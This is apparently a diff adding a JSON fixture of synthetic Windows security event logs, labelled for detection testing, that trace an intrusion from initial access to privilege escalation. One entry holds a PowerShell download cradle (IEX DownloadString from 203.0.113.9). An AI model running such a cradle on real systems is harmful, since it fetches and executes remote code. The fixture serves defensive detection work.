@@ -1,0 +1,38 @@
+[
+  {
+    "label": "win-4104-powershell-download-cradle",
+    "line": "{\"EventID\":4104,\"Channel\":\"Microsoft-Windows-PowerShell/Operational\",\"Computer\":\"FIN-WS-07.corp.local\",\"TimeCreated\":\"2026-08-27T09:00:00.000Z\",\"ScriptBlockText\":\"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1')\",\"Path\":\"\",\"MessageNumber\":1,\"MessageTotal\":1,\"ScriptBlockId\":\"aa11-bb22\",\"UserId\":\"CORP\\\\jdoe\"}"
+  },
+  {
+    "label": "win-1116-amsi-powersploit",
+    "line": "{\"EventID\":1116,\"Channel\":\"Microsoft-Windows-Windows Defender/Operational\",\"Computer\":\"FIN-WS-07.corp.local\",\"TimeCreated\":\"2026-08-27T09:01:00.000Z\",\"Threat Name\":\"Trojan:PowerShell/Powersploit.A\",\"Detection Source\":\"AMSI\",\"Process Name\":\"powershell.exe\",\"Path\":\"file:_C:\\\\Users\\\\jdoe\\\\a.ps1\",\"User\":\"CORP\\\\jdoe\",\"Severity Name\":\"Severe\",\"Action\":\"Quarantine\"}"
+  },
+  {
+    "label": "win-8004-applocker-blocked-mimikatz",
+    "line": "{\"EventID\":8004,\"Channel\":\"Microsoft-Windows-AppLocker/EXE and DLL\",\"Computer\":\"FIN-WS-07.corp.local\",\"TimeCreated\":\"2026-08-27T09:02:00.000Z\",\"PolicyName\":\"EXE\",\"TargetUser\":\"S-1-5-21-1-2-3\",\"FilePath\":\"%OSDRIVE%\\\\USERS\\\\JDOE\\\\DOWNLOADS\\\\MIMIKATZ.EXE\",\"Fqbn\":\"O=UNKNOWN\",\"TargetProcessId\":4444}"
+  },
+  {
+    "label": "win-4776-ntlm-bad-password",
+    "line": "{\"EventID\":4776,\"Channel\":\"Security\",\"Computer\":\"DC-01.corp.local\",\"TimeCreated\":\"2026-08-27T09:04:00.000Z\",\"PackageName\":\"MICROSOFT_AUTHENTICATION_PACKAGE_V1_0\",\"TargetUserName\":\"administrator\",\"Workstation\":\"WKS-99\",\"Status\":\"0xC000006A\"}"
+  },
+  {
+    "label": "win-4672-sedebugprivilege",
+    "line": "{\"EventID\":4672,\"Channel\":\"Security\",\"Computer\":\"DC-01.corp.local\",\"TimeCreated\":\"2026-08-27T09:05:00.000Z\",\"SubjectUserName\":\"svc_backup\",\"SubjectDomainName\":\"CORP\",\"SubjectLogonId\":\"0x3e7\",\"PrivilegeList\":\"SeDebugPrivilege SeTcbPrivilege SeBackupPrivilege\"}"
+  },
+  {
+    "label": "win-4663-payroll-file-access",
+    "line": "{\"EventID\":4663,\"Channel\":\"Security\",\"Computer\":\"FS-01.corp.local\",\"TimeCreated\":\"2026-08-27T09:06:00.000Z\",\"SubjectUserName\":\"jdoe\",\"SubjectDomainName\":\"CORP\",\"ObjectType\":\"File\",\"ObjectName\":\"C:\\\\Finance\\\\payroll_2026.xlsx\",\"AccessMask\":\"0x2\",\"ProcessName\":\"C:\\\\Windows\\\\explorer.exe\",\"HandleId\":\"0x1a4\"}"
+  },
+  {
+    "label": "win-4719-audit-policy-disabled",
+    "line": "{\"EventID\":4719,\"Channel\":\"Security\",\"Computer\":\"DC-01.corp.local\",\"TimeCreated\":\"2026-08-27T09:07:00.000Z\",\"SubjectUserName\":\"admin\",\"SubjectDomainName\":\"CORP\",\"CategoryId\":\"System\",\"SubcategoryId\":\"Security State Change\",\"AuditPolicyChanges\":\"Success removed, Failure removed\"}"
+  },
+  {
+    "label": "win-4728-added-to-domain-admins",
+    "line": "{\"EventID\":4728,\"Channel\":\"Security\",\"Computer\":\"DC-01.corp.local\",\"TimeCreated\":\"2026-08-27T09:08:00.000Z\",\"SubjectUserName\":\"admin\",\"SubjectDomainName\":\"CORP\",\"MemberName\":\"CN=jdoe,OU=Users,DC=corp,DC=local\",\"MemberSid\":\"S-1-5-21-9\",\"TargetUserName\":\"Domain Admins\",\"TargetDomainName\":\"CORP\"}"
+  },
+  {
+    "label": "win-5157-wfp-blocked-fake-svchost",
+    "line": "{\"EventID\":5157,\"Channel\":\"Security\",\"Computer\":\"FIN-WS-07.corp.local\",\"TimeCreated\":\"2026-08-27T09:09:00.000Z\",\"ProcessID\":4444,\"Application\":\"\\\\device\\\\harddiskvolume2\\\\users\\\\public\\\\svchost.exe\",\"Direction\":\"%%14593\",\"SourceAddress\":\"10.4.9.7\",\"SourcePort\":\"51999\",\"DestAddress\":\"203.0.113.9\",\"DestPort\":\"443\",\"Protocol\":\"6\",\"FilterRTID\":\"77\"}"
+  }
+]
